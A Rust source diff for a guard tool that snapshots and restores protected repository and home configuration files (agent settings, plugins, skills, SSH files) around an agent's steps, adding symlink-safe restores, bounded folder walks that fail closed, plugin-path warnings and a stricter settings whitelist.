@@ -54,6 +54,9 @@ struct Snapshot {
     /// Watched folders with more files than the watch limit: they cannot be fully checked, so a
     /// step is refused (fail closed) until the folder is smaller.
     truncated: Vec<String>,
+    /// Set with `reset`: the paths that differed from HEAD when the record was rebuilt (shown
+    /// to the owner when the next step asks).
+    rebuilt: Vec<String>,
 }
 
 /// One path: its content hash read from disk (None when absent) and its index line ("TAG mode
@@ -62,6 +65,10 @@ struct Snapshot {
 struct Entry {
     wt: Option<String>,
     idx: String,
+    /// Home files only: where the path pointed when it was a symlink to a regular file (empty
+    /// otherwise). `wt` then holds the content hash of the target.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    link: String,
 }
 
 /// What the after-check found.
@@ -227,8 +234,11 @@ fn repo_dir(state: &Path, root: &Path) -> PathBuf {
 }
 
 /// The owner's clear for one repo (`kojo guard reset --repo .`): removes that repo's record and
-/// copies from the state folder. The next step finds no record, rebuilds it from HEAD and asks.
-/// Other repos' records stay. Returns whether a record existed.
+/// saved copies from the state folder. The next step finds no record, so it does not deny: its
+/// before snapshot becomes the new accepted state (the protected repo paths as they are, the home
+/// files as they are), with no ask. The owner reviews the change before resetting. (Only a step
+/// whose own snapshot is missing is rebuilt from HEAD, and that one asks.) Other repos' records
+/// stay. Returns whether a record existed.
 pub fn reset_repo(state: &Path, root: &Path) -> Result<bool, String> {
     let d = repo_dir(state, root);
     if !d.exists() {
@@ -236,6 +246,21 @@ pub fn reset_repo(state: &Path, root: &Path) -> Result<bool, String> {
     }
     std::fs::remove_dir_all(&d).map_err(|e| format!("cannot remove {}: {e}", d.display()))?;
     Ok(true)
+}
+
+/// `kojo guard reset --all`: every repo's record under the state folder (the signing key stays).
+/// Returns how many repos were cleared.
+pub fn reset_all(state: &Path) -> Result<usize, String> {
+    let mut n = 0;
+    for e in std::fs::read_dir(state).into_iter().flatten().flatten() {
+        let p = e.path();
+        if e.file_type().is_ok_and(|t| t.is_dir()) {
+            std::fs::remove_dir_all(&p)
+                .map_err(|e| format!("cannot remove {}: {e}", p.display()))?;
+            n += 1;
+        }
+    }
+    Ok(n)
 }
 
 fn write_signed(state: &Path, file: &Path, snap: &Snapshot) -> Result<(), String> {
@@ -493,7 +518,12 @@ fn home_restores(key: &str) -> bool {
 /// key is compared, so a key that runs a command (fileSuggestion, customHeadersHelper,
 /// processWrapper, prependPlugins, sshHostCommands, ...) counts without being listed, and so does
 /// a key added by a later version. This short list is the only thing that can hide a change.
+/// Every key here is confirmed against the published settings schema (schemastore
+/// claude-code-settings.json) except modelSettings, which is kept on the strength of what
+/// /effort and the /model slider write and is checked to that one shape; a key whose type is
+/// not confirmed is not on the list.
 const SETTINGS_CHURN: [&str; 16] = [
+    "modelSettings",
     "$schema",
     "theme",
     "model",
@@ -504,7 +534,6 @@ const SETTINGS_CHURN: [&str; 16] = [
     "agentPushNotifEnabled",
     "spinnerTipsEnabled",
     "alwaysThinkingEnabled",
-    "feedbackSurveyState",
     "cleanupPeriodDays",
     "includeCoAuthoredBy",
     "language",
@@ -528,9 +557,32 @@ const SETTINGS_THEMES: [&str; 7] = [
 fn churn_value_ok(key: &str, v: &serde_json::Value) -> bool {
     let one_of = |l: &[&str]| v.as_str().is_some_and(|s| l.contains(&s));
     match key {
-        "$schema" | "model" | "fallbackModel" | "outputStyle" | "language" => v.is_string(),
-        "theme" => one_of(&SETTINGS_THEMES),
-        "effortLevel" => one_of(&["low", "medium", "high"]),
+        "$schema" | "model" | "outputStyle" | "language" => v.is_string(),
+        // The published schema: an array of at most three strings. A bare string fails it.
+        "fallbackModel" => v
+            .as_array()
+            .is_some_and(|a| a.len() <= 3 && a.iter().all(|x| x.is_string())),
+        "theme" => {
+            one_of(&SETTINGS_THEMES)
+                || v.as_str()
+                    .is_some_and(|s| s.len() > 7 && s.starts_with("custom:"))
+        }
+        "effortLevel" => one_of(&["low", "medium", "high", "xhigh"]),
+        // What /effort and the /model slider write: { "<model>": { effortLevel, maxEffortLevel,
+        // autoCompactWindow } } and nothing else, each of its documented type.
+        "modelSettings" => v.as_object().is_some_and(|o| {
+            o.values().all(|m| {
+                m.as_object().is_some_and(|m| {
+                    m.iter().all(|(k, x)| match k.as_str() {
+                        "effortLevel" | "maxEffortLevel" => x.as_str().is_some_and(|s| {
+                            ["low", "medium", "high", "xhigh", "max"].contains(&s)
+                        }),
+                        "autoCompactWindow" => x.as_u64().is_some_and(|n| n >= 1),
+                        _ => false,
+                    })
+                })
+            })
+        }),
         "autoUpdatesChannel" => one_of(&["latest", "stable"]),
         "tui" => one_of(&["default", "fullscreen"]),
         "agentPushNotifEnabled"
@@ -538,8 +590,10 @@ fn churn_value_ok(key: &str, v: &serde_json::Value) -> bool {
         | "alwaysThinkingEnabled"
         | "includeCoAuthoredBy"
         | "verbose" => v.is_boolean(),
-        "feedbackSurveyState" => v.is_object(),
-        "cleanupPeriodDays" => v.as_u64().is_some_and(|n| n >= 1),
+        // An integer from 1 to 2^53 - 1 (above it Claude Code rejects the file).
+        "cleanupPeriodDays" => v
+            .as_u64()
+            .is_some_and(|n| (1..=9_007_199_254_740_991).contains(&n)),
         _ => false,
     }
 }
@@ -671,6 +725,30 @@ fn codex_digest(bytes: &[u8]) -> String {
             c.push(l);
         }
     }
+    // Codex's own bookkeeping tables: only `key = bool | number | simple string` lines.
+    let simple_key = |k: &str| {
+        !k.is_empty()
+            && (k
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || "_-".contains(c))
+                || (k.len() > 2
+                    && k.starts_with('"')
+                    && k.ends_with('"')
+                    && simple(&k[1..k.len() - 1])))
+    };
+    let simple_val = |v: &str| {
+        v == "true"
+            || v == "false"
+            || (v.chars().any(|c| c.is_ascii_digit())
+                && v.chars().all(|c| c.is_ascii_digit() || "-.".contains(c)))
+            || (v.len() > 2 && v.starts_with('"') && v.ends_with('"') && simple(&v[1..v.len() - 1]))
+    };
+    let kv = |t: &str| {
+        t.is_empty()
+            || t.split_once(" = ")
+                .is_some_and(|(k, v)| simple_key(k) && simple_val(v))
+    };
+    let mut seen: BTreeSet<&str> = BTreeSet::new();
     let mut kept: Vec<&str> = Vec::new();
     for (i, c) in chunks.iter().enumerate() {
         if i == 0 {
@@ -681,16 +759,28 @@ fn codex_digest(bytes: &[u8]) -> String {
             );
             continue;
         }
-        let trust_only = c[0]
-            .strip_prefix("[projects.\"")
-            .and_then(|r| r.strip_suffix("\"]"))
-            .is_some_and(|p| !p.is_empty() && !p.contains(['"', '\\']))
+        // A header seen before stays in the digest (a repeated table is invalid TOML, and dropping
+        // it would hide the repeat).
+        let first = seen.insert(c[0]);
+        let trusts = c[1..].iter().filter(|t| !t.is_empty()).count();
+        let trust_only = first
+            && trusts <= 1
+            && c[0]
+                .strip_prefix("[projects.\"")
+                .and_then(|r| r.strip_suffix("\"]"))
+                .is_some_and(|p| !p.is_empty() && !p.contains(['"', '\\']))
             && c[1..].iter().all(|t| {
                 t.is_empty()
                     || *t == "trust_level = \"trusted\""
                     || *t == "trust_level = \"untrusted\""
             });
-        if !trust_only {
+        let bookkeeping = first
+            && matches!(
+                c[0],
+                "[notice]" | "[notice.model_migrations]" | "[tui]" | "[tui.model_availability_nux]"
+            )
+            && c[1..].iter().all(|t| kv(t));
+        if !trust_only && !bookkeeping {
             kept.extend(c.iter().copied());
         }
     }
@@ -729,25 +819,31 @@ fn narrow_digest(rel: &str, bytes: &[u8]) -> Option<String> {
 /// counts matches.
 fn same_entry(key: &str, a: &Entry, b: &Entry) -> bool {
     if is_outside(key) && a.idx.starts_with("k:") && b.idx.starts_with("k:") {
-        return a.idx == b.idx;
+        return a.idx == b.idx && a.link == b.link;
     }
     a == b
 }
 
 const HOME_MAX_BYTES: u64 = 1 << 20;
 
-/// Most files one watched folder may hold. Past it the guard cannot check the folder, so it says
-/// so and refuses the step (fail closed) instead of silently watching part of it.
-const WATCH_CAP: usize = 3000;
+/// Most files one watched folder may hold (counted after the filter below). Past it the guard
+/// cannot check the folder, so it says so and refuses the step (fail closed) instead of silently
+/// watching part of it.
+const WATCH_CAP: usize = 20000;
+/// Most entries one walk may look at (files that are not watched included), and the deepest
+/// nesting it follows. Past either the walk stops and fails closed, the same way.
+const SCAN_CAP: usize = 300_000;
+const DEPTH_CAP: u32 = 64;
 
 /// Which files of a watched folder count.
 #[derive(Clone, Copy, PartialEq)]
 enum Walk {
     /// Every file.
     All,
-    /// Every file, except the clones and data Claude Code manages under ~/.claude/plugins.
+    /// Code and config files, except the clones and data Claude Code manages under
+    /// ~/.claude/plugins.
     Plugins,
-    /// A plugin root (a folder with `.claude-plugin`) in full; elsewhere only the files that can
+    /// A plugin root (a folder with `.claude-plugin`) like Plugins; elsewhere only the files that can
     /// run something (a skill's SKILL.md can carry hooks): the whole tree is 48 MB on a real box.
     Skills,
 }
@@ -762,62 +858,141 @@ fn skill_component(name: &str, rel: &str) -> bool {
         .any(|d| rel.contains(d))
 }
 
-/// Paths (relative to the base, symlinked folders followed) of the watched files under `dir`.
-fn walk_watch(
-    dir: &Path,
-    rel: &str,
-    depth: u8,
-    mode: Walk,
-    full: bool,
-    out: &mut Vec<String>,
-    truncated: &mut bool,
-) {
-    if depth == 0 {
-        return;
+/// A file inside a plugin that can run, load or steer something: components, hook and monitor
+/// files, anything with a code or config extension, anything executable. Media, docs, locks and
+/// other data do not count (a plugin can hold thousands).
+fn code_file(name: &str, rel: &str, m: &std::fs::Metadata) -> bool {
+    const DIRS: [&str; 6] = [
+        "/commands/",
+        "/agents/",
+        "/synced/",
+        "/mcpb/",
+        "/output-styles/",
+        "/rules/",
+    ];
+    const EXT: [&str; 20] = [
+        "sh", "bash", "zsh", "fish", "js", "mjs", "cjs", "ts", "mts", "py", "rb", "pl", "ps1",
+        "bat", "cmd", "json", "toml", "yaml", "yml", "jsonc",
+    ];
+    if skill_component(name, rel) || DIRS.iter().any(|d| rel.contains(d)) {
+        return true;
     }
-    let mut entries: Vec<(String, PathBuf)> = std::fs::read_dir(dir)
-        .into_iter()
-        .flatten()
-        .flatten()
-        .map(|e| (e.file_name().to_string_lossy().to_string(), e.path()))
-        .collect();
-    entries.sort();
-    let full = full || (mode == Walk::Skills && dir.join(".claude-plugin").exists());
-    for (name, path) in entries {
-        if out.len() >= WATCH_CAP {
-            *truncated = true;
+    if name
+        .rsplit_once('.')
+        .is_some_and(|(_, e)| EXT.contains(&e.to_ascii_lowercase().as_str()))
+    {
+        return true;
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        if m.permissions().mode() & 0o111 != 0 {
+            return true;
+        }
+    }
+    #[cfg(not(unix))]
+    let _ = m;
+    false
+}
+
+struct Walker {
+    mode: Walk,
+    /// The text of installed_plugins.json: a plugin version folder marked .orphaned_at that is
+    /// not in it is a leftover of an update and is skipped.
+    installed: String,
+    seen: BTreeSet<PathBuf>,
+    out: Vec<String>,
+    scanned: usize,
+    truncated: bool,
+}
+
+impl Walker {
+    /// Paths (relative to the base) of the watched files under `dir`. A folder reached through a
+    /// symlink is read (so a change in its target is seen) and listed as its own entry holding the
+    /// link target; each folder is read once (a visited set of real paths, so a loop ends).
+    fn walk(&mut self, dir: &Path, rel: &str, depth: u32, full: bool, in_nm: bool) {
+        if depth > DEPTH_CAP {
+            self.truncated = true;
             return;
         }
-        if matches!(name.as_str(), "node_modules" | ".git")
-            || (mode == Walk::Plugins
-                && rel == ".claude/plugins"
-                && matches!(name.as_str(), "marketplaces" | "data"))
+        if self.mode == Walk::Plugins
+            && dir.join(".orphaned_at").exists()
+            && !self.installed.contains(dir.to_string_lossy().as_ref())
         {
-            continue;
+            return;
         }
-        let r = format!("{rel}/{name}");
-        let Ok(m) = std::fs::symlink_metadata(&path) else {
-            continue;
-        };
-        let is_dir = m.is_dir()
-            || (m.file_type().is_symlink() && std::fs::metadata(&path).is_ok_and(|x| x.is_dir()));
-        if is_dir {
-            walk_watch(&path, &r, depth - 1, mode, full, out, truncated);
-        } else if m.is_file() || m.file_type().is_symlink() {
-            if mode == Walk::Skills && !full && !skill_component(&name, &r) {
+        let mut entries: Vec<(String, PathBuf)> = std::fs::read_dir(dir)
+            .into_iter()
+            .flatten()
+            .flatten()
+            .map(|e| (e.file_name().to_string_lossy().to_string(), e.path()))
+            .collect();
+        entries.sort();
+        let full = full || (self.mode != Walk::All && dir.join(".claude-plugin").exists());
+        for (name, path) in entries {
+            self.scanned += 1;
+            if self.out.len() >= WATCH_CAP || self.scanned > SCAN_CAP {
+                self.truncated = true;
+                return;
+            }
+            let nm = name == "node_modules";
+            if name == ".git"
+                || (nm && !(full && self.mode != Walk::All))
+                || (self.mode == Walk::Plugins
+                    && rel == ".claude/plugins"
+                    && matches!(name.as_str(), "marketplaces" | "data"))
+            {
                 continue;
             }
-            out.push(r);
+            let r = format!("{rel}/{name}");
+            let Ok(m) = std::fs::symlink_metadata(&path) else {
+                continue;
+            };
+            let linked_dir =
+                m.file_type().is_symlink() && std::fs::metadata(&path).is_ok_and(|x| x.is_dir());
+            if linked_dir || m.is_dir() {
+                if linked_dir {
+                    self.out.push(r.clone());
+                }
+                let real = std::fs::canonicalize(&path).unwrap_or_else(|_| path.clone());
+                if self.seen.insert(real) {
+                    self.walk(&path, &r, depth + 1, full, in_nm || nm);
+                }
+            } else if m.is_file() || m.file_type().is_symlink() {
+                let meta = if m.file_type().is_symlink() {
+                    std::fs::metadata(&path).unwrap_or(m)
+                } else {
+                    m
+                };
+                let want = match self.mode {
+                    Walk::All => true,
+                    _ if in_nm => name
+                        .rsplit_once('.')
+                        .is_some_and(|(_, e)| matches!(e, "js" | "mjs" | "cjs" | "json" | "sh")),
+                    Walk::Plugins => code_file(&name, &r, &meta),
+                    Walk::Skills if full => code_file(&name, &r, &meta),
+                    Walk::Skills => skill_component(&name, &r),
+                };
+                if want {
+                    self.out.push(r);
+                }
+            }
         }
     }
 }
 
 /// Every outside-the-repo key to watch (existing or not), from the shared list in guard.rs, and
-/// the watched folders that hold too many files to check.
+/// the watched folders the guard could not read in full (too many files or too deep).
 fn home_watch() -> (Vec<String>, Vec<String>) {
     let home = crate::guard::home_dir();
     let xdg = crate::guard::xdg_config_dir();
     let xdg_data = crate::guard::xdg_data_dir();
+    let installed = home
+        .as_ref()
+        .and_then(|h| {
+            std::fs::read_to_string(h.join(".claude/plugins/installed_plugins.json")).ok()
+        })
+        .unwrap_or_default();
     let mut v: Vec<String> = Vec::new();
     let mut too_many: Vec<String> = Vec::new();
     for r in crate::guard::home_watch_roots()
@@ -860,28 +1035,27 @@ fn home_watch() -> (Vec<String>, Vec<String>) {
                 v.push(format!("{prefix}{rel}/authorized_keys"));
                 v.push(format!("{prefix}{rel}/config"));
             } else if r.dir {
-                let (mode, depth) = match r.rel {
-                    ".claude/plugins" => (Walk::Plugins, 10),
-                    ".claude/skills" => (Walk::Skills, 10),
-                    ".claude/agents" | ".claude/commands" | ".claude/hooks" | ".cursor/rules"
-                    | ".codex/rules" => (Walk::All, 10),
-                    _ => (Walk::All, 3),
+                let mode = match r.rel {
+                    ".claude/plugins" => Walk::Plugins,
+                    ".claude/skills" => Walk::Skills,
+                    _ => Walk::All,
                 };
-                let mut files = Vec::new();
-                let mut cut = false;
-                walk_watch(
-                    &base.join(&rel),
-                    &rel,
-                    depth,
+                let dir = base.join(&rel);
+                let mut w = Walker {
                     mode,
-                    false,
-                    &mut files,
-                    &mut cut,
-                );
-                if cut {
+                    installed: installed.clone(),
+                    seen: BTreeSet::new(),
+                    out: Vec::new(),
+                    scanned: 0,
+                    truncated: false,
+                };
+                w.seen
+                    .insert(std::fs::canonicalize(&dir).unwrap_or_else(|_| dir.clone()));
+                w.walk(&dir, &rel, 0, false, false);
+                if w.truncated {
                     too_many.push(format!("{prefix}{rel}"));
                 }
-                v.extend(files.into_iter().map(|f| format!("{prefix}{f}")));
+                v.extend(w.out.into_iter().map(|f| format!("{prefix}{f}")));
             } else {
                 v.push(format!("{prefix}{rel}"));
             }
@@ -895,6 +1069,7 @@ fn home_watch() -> (Vec<String>, Vec<String>) {
 fn read_home_entry(abs: &Path, key: &str, blobs: &Path) -> Entry {
     let rel = key.strip_prefix(HOMEKEY).unwrap_or(key);
     let mut idx = String::new();
+    let mut link = String::new();
     let meta = std::fs::symlink_metadata(abs);
     let wt = match meta {
         Err(_) => {
@@ -919,45 +1094,121 @@ fn read_home_entry(abs: &Path, key: &str, blobs: &Path) -> Entry {
             let to = std::fs::read_link(abs).unwrap_or_default();
             Some(format!("link:{}", to.display()))
         }
-        Ok(_) => match std::fs::read(abs) {
-            Err(_) => Some("unreadable".to_string()),
-            Ok(bytes) if rel == ".claude.json" => Some(claude_json_digest(&bytes)),
-            Ok(bytes) => {
-                let h = hex::encode(Sha256::digest(&bytes));
-                if let Some(d) = narrow_digest(rel, &bytes) {
-                    idx = format!("k:{d}");
-                }
-                // Copies only for files that are restored, and only small ones (never keys).
-                if home_restores(key) && bytes.len() as u64 <= HOME_MAX_BYTES {
-                    let b = blobs.join(&h);
-                    if !b.exists() {
-                        let _ = std::fs::create_dir_all(blobs);
-                        let _ = std::fs::write(&b, &bytes);
-                        #[cfg(unix)]
-                        {
-                            use std::os::unix::fs::PermissionsExt;
-                            let _ = std::fs::set_permissions(
-                                &b,
-                                std::fs::Permissions::from_mode(0o600),
-                            );
-                        }
+        Ok(m) => {
+            // A link to a regular file: its content is read through the link, and where it
+            // points is kept, so a restore can tell a swapped link from a write through it.
+            if m.file_type().is_symlink() {
+                link = std::fs::read_link(abs)
+                    .map(|p| p.to_string_lossy().to_string())
+                    .unwrap_or_default();
+            }
+            match std::fs::read(abs) {
+                Err(_) => Some("unreadable".to_string()),
+                Ok(bytes) if rel == ".claude.json" => Some(claude_json_digest(&bytes)),
+                Ok(bytes) => {
+                    let h = hex::encode(Sha256::digest(&bytes));
+                    if let Some(d) = narrow_digest(rel, &bytes) {
+                        idx = format!("k:{d}");
                     }
-                    Some(h)
-                } else if home_restores(key) {
-                    Some(format!("large:{h}"))
-                } else {
-                    Some(h)
+                    // Copies only for files that are restored, and only small ones (never keys).
+                    if home_restores(key) && bytes.len() as u64 <= HOME_MAX_BYTES {
+                        let b = blobs.join(&h);
+                        if !b.exists() {
+                            let _ = std::fs::create_dir_all(blobs);
+                            let _ = std::fs::write(&b, &bytes);
+                            #[cfg(unix)]
+                            {
+                                use std::os::unix::fs::PermissionsExt;
+                                let _ = std::fs::set_permissions(
+                                    &b,
+                                    std::fs::Permissions::from_mode(0o600),
+                                );
+                            }
+                        }
+                        Some(h)
+                    } else if home_restores(key) {
+                        Some(format!("large:{h}"))
+                    } else {
+                        Some(h)
+                    }
                 }
             }
-        },
+        }
     };
-    Entry { wt, idx }
+    Entry { wt, idx, link }
+}
+
+/// A step touched the plugin registries: warn (the change itself is put back) about a marketplace
+/// that is a local folder or file, and about a plugin installPath outside the home folder. Both
+/// load code from a place the guard does not watch.
+fn plugin_path_warnings(pre: &Snapshot, now: &Snapshot, a: &mut After) {
+    let Some(home) = crate::guard::home_dir() else {
+        return;
+    };
+    for (rel, kind) in [
+        (".claude/plugins/known_marketplaces.json", 0),
+        (".claude/plugins/installed_plugins.json", 1),
+    ] {
+        let key = format!("{HOMEKEY}{rel}");
+        let (p, n) = (
+            pre.files.get(&key).cloned().unwrap_or_default(),
+            now.files.get(&key).cloned().unwrap_or_default(),
+        );
+        if same_entry(&key, &p, &n) {
+            continue;
+        }
+        let Ok(v) = std::fs::read(home.join(rel))
+            .map_err(|_| ())
+            .and_then(|b| serde_json::from_slice::<serde_json::Value>(&b).map_err(|_| ()))
+        else {
+            continue;
+        };
+        if kind == 0 {
+            for (name, e) in v.as_object().into_iter().flatten() {
+                let src = e.get("source");
+                let how = src.and_then(|s| s.get("source")).and_then(|s| s.as_str());
+                if matches!(how, Some("directory" | "file")) {
+                    let at = src.and_then(|s| s.get("path")).and_then(|s| s.as_str());
+                    a.warnings.push(format!(
+                        "marketplace {name} is a local {} ({}): its plugins load from a place the guard does not watch",
+                        how.unwrap_or("folder"),
+                        at.unwrap_or("?")
+                    ));
+                }
+            }
+        } else {
+            let mut paths = Vec::new();
+            install_paths(&v, &mut paths);
+            for ip in paths {
+                if !Path::new(&ip).starts_with(&home) {
+                    a.warnings.push(format!(
+                        "a plugin installPath is outside the home folder ({ip}): it loads from a place the guard does not watch"
+                    ));
+                }
+            }
+        }
+    }
+}
+
+fn install_paths(v: &serde_json::Value, out: &mut Vec<String>) {
+    match v {
+        serde_json::Value::Object(o) => {
+            for (k, x) in o {
+                match (k.as_str(), x.as_str()) {
+                    ("installPath", Some(s)) => out.push(s.to_string()),
+                    _ => install_paths(x, out),
+                }
+            }
+        }
+        serde_json::Value::Array(a) => a.iter().for_each(|x| install_paths(x, out)),
+        _ => {}
+    }
 }
 
 /// The message for a watched folder over the watch limit.
 fn too_many_note(folders: &[String]) -> String {
     format!(
-        "more than {WATCH_CAP} files under {}, so the guard cannot check them all and refuses to guess (the watch limit). The owner shrinks the folder",
+        "more than {WATCH_CAP} code and config files (or too many folders, or too deep) under {}, so the guard cannot check them all and refuses to guess (the watch limit). kojo guard reset does not clear this; the owner shrinks or moves the folder",
         folders.iter().map(|f| shown(f)).collect::<Vec<_>>().join(", ")
     )
 }
@@ -996,6 +1247,7 @@ fn read_entry(abs: &Path, blobs: &Path, idx: Option<&String>) -> Entry {
     Entry {
         wt,
         idx: idx.cloned().unwrap_or_default(),
+        link: String::new(),
     }
 }
 
@@ -1584,7 +1836,11 @@ fn add_remote_commits(
 
 // ---------- compare and restore ----------
 
-fn write_from_blob(blobs: &Path, abs: &Path, sha: &str) -> Result<(), String> {
+/// Put a saved copy back. `through`: the path is the owner's own link (stow style) and still
+/// points where it did, so the content goes to its target and the link stays. Otherwise a link
+/// found at the path was swapped in by the step: it is replaced by a real file, never written
+/// through.
+fn write_from_blob(blobs: &Path, abs: &Path, sha: &str, through: bool) -> Result<(), String> {
     if sha.starts_with("large:") {
         return Err(
             "the file is over 1 MB, so no copy of it was saved; the owner puts it back".to_string(),
@@ -1594,9 +1850,7 @@ fn write_from_blob(blobs: &Path, abs: &Path, sha: &str) -> Result<(), String> {
     if let Some(d) = abs.parent() {
         std::fs::create_dir_all(d).map_err(|e| e.to_string())?;
     }
-    // A link that was swapped in is replaced by a real file, never written through (the write
-    // would land on whatever the link points at).
-    if std::fs::symlink_metadata(abs).is_ok_and(|m| m.file_type().is_symlink()) {
+    if !through && std::fs::symlink_metadata(abs).is_ok_and(|m| m.file_type().is_symlink()) {
         std::fs::remove_file(abs).map_err(|e| e.to_string())?;
     }
     let existed = abs.exists();
@@ -1653,6 +1907,38 @@ fn restore_from(root: &Path, rev: &str, key: &str) -> Result<(), String> {
     }
 }
 
+/// The first ancestor folder of a home key (below the base folder) that is a symlink.
+fn link_ancestor(abs: &Path, key: &str) -> Option<PathBuf> {
+    let rel = key
+        .strip_prefix(HOMEKEY)
+        .or_else(|| key.strip_prefix(XDGKEY))
+        .or_else(|| key.strip_prefix(XDGDATAKEY))?;
+    let mut p = abs;
+    for _ in 1..Path::new(rel).components().count() {
+        p = p.parent()?;
+        if std::fs::symlink_metadata(p).is_ok_and(|m| m.file_type().is_symlink()) {
+            return Some(p.to_path_buf());
+        }
+    }
+    None
+}
+
+/// Replace whatever is at `abs` (a link, a file) by a symlink to `to`. Only the path itself is
+/// removed, never anything behind it.
+fn relink(abs: &Path, to: &str) -> Result<(), String> {
+    remove(abs)?;
+    #[cfg(unix)]
+    {
+        if let Some(d) = abs.parent() {
+            std::fs::create_dir_all(d).map_err(|e| e.to_string())?;
+        }
+        std::os::unix::fs::symlink(to, abs).map_err(|e| e.to_string())?;
+    }
+    #[cfg(not(unix))]
+    let _ = to;
+    Ok(())
+}
+
 fn restore_entry(
     root: &Path,
     gd: &Path,
@@ -1662,25 +1948,40 @@ fn restore_entry(
     now: &Entry,
 ) -> Result<(), String> {
     let abs = abs_of(root, gd, key);
-    if pre.wt != now.wt {
+    if is_outside(key) {
+        // Never write or remove through a link that is an ancestor of the path.
+        if let Some(l) = link_ancestor(&abs, key) {
+            return Err(format!(
+                "it is reached through the link {}; the guard never writes into a link target, so the owner puts it back",
+                l.display()
+            ));
+        }
+    }
+    if pre.wt != now.wt || pre.link != now.link {
         match pre.wt.as_deref() {
-            Some(l) if l.starts_with("link:") => {
-                remove(&abs)?;
-                #[cfg(unix)]
-                {
-                    if let Some(d) = abs.parent() {
-                        std::fs::create_dir_all(d).map_err(|e| e.to_string())?;
-                    }
-                    std::os::unix::fs::symlink(&l["link:".len()..], &abs)
-                        .map_err(|e| e.to_string())?;
-                }
-            }
+            Some(l) if l.starts_with("link:") => relink(&abs, &l["link:".len()..])?,
             Some("dir") | Some("unreadable") => {
                 return Err(format!(
                     "{key} was not a readable file before; not restored"
                 ))
             }
-            Some(sha) => write_from_blob(blobs, &abs, sha)?,
+            Some(sha) => {
+                // The owner's own link to a file (stow style): the link comes back first if it
+                // was swapped, then the content goes through it. A link a step put at a path
+                // that held a plain file is replaced by the file.
+                if !pre.link.is_empty() && now.link != pre.link {
+                    relink(&abs, &pre.link)?;
+                } else if pre.link.is_empty() && !now.link.is_empty() {
+                    remove(&abs)?;
+                }
+                let h = std::fs::read(&abs)
+                    .ok()
+                    .map(|b| hex::encode(Sha256::digest(&b)));
+                let want = sha.strip_prefix("large:").unwrap_or(sha);
+                if h.as_deref() != Some(want) || sha.starts_with("large:") {
+                    write_from_blob(blobs, &abs, sha, !pre.link.is_empty())?;
+                }
+            }
             None => remove(&abs)?,
         }
     }
@@ -1854,7 +2155,23 @@ fn settle(
     if !now.truncated.is_empty() {
         a.problems.push(too_many_note(&now.truncated));
     }
+    plugin_path_warnings(pre, &now, a);
     let keys: BTreeSet<&String> = pre.files.keys().chain(now.files.keys()).collect();
+    // Links to folders that changed in the step (added, deleted, re-pointed): the files seen
+    // through them are not restored one by one (that would write through the link). The link is
+    // put back, then those files are read again and must match.
+    let moved_links: Vec<String> = keys
+        .iter()
+        .filter(|k| is_outside(k))
+        .filter(|k| {
+            let p = pre.files.get(**k).cloned().unwrap_or_default();
+            let n = now.files.get(**k).cloned().unwrap_or_default();
+            let is_link = |e: &Entry| e.wt.as_deref().is_some_and(|w| w.starts_with("link:"));
+            (is_link(&p) || is_link(&n)) && p != n
+        })
+        .map(|k| (*k).clone())
+        .collect();
+    let mut deferred: Vec<(String, Entry, String)> = Vec::new();
     for key in keys {
         if key == CONFIG_KEY {
             continue;
@@ -1868,6 +2185,13 @@ fn settle(
             continue;
         }
         if is_outside(key) {
+            if let Some(l) = moved_links
+                .iter()
+                .find(|l| key.starts_with(&format!("{l}/")))
+            {
+                deferred.push((key.clone(), p, l.clone()));
+                continue;
+            }
             let name = shown(key);
             a.changed.push(name.clone());
             if !home_restores(key) {
@@ -1897,10 +2221,20 @@ fn settle(
             }
         }
     }
+    for (key, p, l) in deferred {
+        let n = read_home_entry(&abs_of(root, &gd, &key), &key, blobs);
+        if same_entry(&key, &p, &n) {
+            continue;
+        }
+        ok = false;
+        let name = shown(&key);
+        a.changed.push(name.clone());
+        a.problems.push(format!("{name} changed through the link {}. The guard put the link back but never writes into a link target; the owner reviews the target and puts the file back, and every step is refused until then", shown(&l)));
+    }
     if now.config != pre.config {
         a.changed.push("git config".into());
         let res = match pre.files.get(CONFIG_KEY).and_then(|e| e.wt.clone()) {
-            Some(sha) => write_from_blob(blobs, &gd.join("config"), &sha),
+            Some(sha) => write_from_blob(blobs, &gd.join("config"), &sha, false),
             None => Err("no saved copy".into()),
         };
         match res {
@@ -2268,7 +2602,12 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
                 return Some((true, format!("protected paths or refs changed since the last checked step (a late background write or push, or an edit outside the agent): {}. {}.", d.join(", "), clear(state))));
             }
             if last.reset {
-                verdict = Some((false, "the guard's record went missing and was rebuilt from HEAD, so this step needs the owner's yes".to_string()));
+                let list = if last.rebuilt.is_empty() {
+                    "no protected repo path differed from HEAD; files outside the repo are taken as they are now".to_string()
+                } else {
+                    format!("these protected paths differed from HEAD and were put back to it: {}; files outside the repo are taken as they are now", last.rebuilt.join(", "))
+                };
+                verdict = Some((false, format!("the guard's record went missing (or the owner reset it) and was rebuilt from HEAD, so this step needs the owner's yes. {list}")));
             }
             // A process an earlier step left running: kill aimed at it runs, anything else asks.
             let alive: Vec<(u32, String)> = last
@@ -2461,6 +2800,7 @@ fn rebuild_from_head(root: &Path, state: &Path, dir: &Path, blobs: &Path, a: &mu
     b.remotes = r.0;
     b.remote_skipped = r.1;
     b.reset = true;
+    b.rebuilt = a.changed.clone();
     if let Err(e) = write_signed(state, &dir.join("last.json"), &b) {
         a.problems
             .push(format!("could not record the rebuilt state: {e}"));
@@ -3144,7 +3484,7 @@ mod tests {
         assert_eq!(a.exit_code(), 2);
         assert_eq!(get(t.d(), CI).unwrap(), "ci: 1\n");
         let (b, a) = t.step("s2", "true", "");
-        assert!(b.is_some_and(|(d, w)| !d && w.contains("rebuilt")));
+        assert!(b.is_some_and(|(d, w)| !d && w.contains("rebuilt") && w.contains(CI)));
         assert!(a.clean());
         let (b, _) = t.step("s3", "true", "");
         assert!(b.is_none());
@@ -4136,10 +4476,16 @@ mod tests {
             "{\"plugins\":{}}\n",
         );
         put(&h, ".claude/plugins/known_marketplaces.json", "{}\n");
+        // A plugin root (it has .claude-plugin): its node_modules code is watched too.
         put(
             &h,
-            ".claude/plugins/cache/mk/pl/1.0/node_modules/x/hooks/a.js",
-            "x\n",
+            ".claude/plugins/cache/mk/pl/1.0/.claude-plugin/plugin.json",
+            "{}\n",
+        );
+        put(
+            &h,
+            ".claude/plugins/cache/mk/pl/1.0/node_modules/x/index.js",
+            "ok\n",
         );
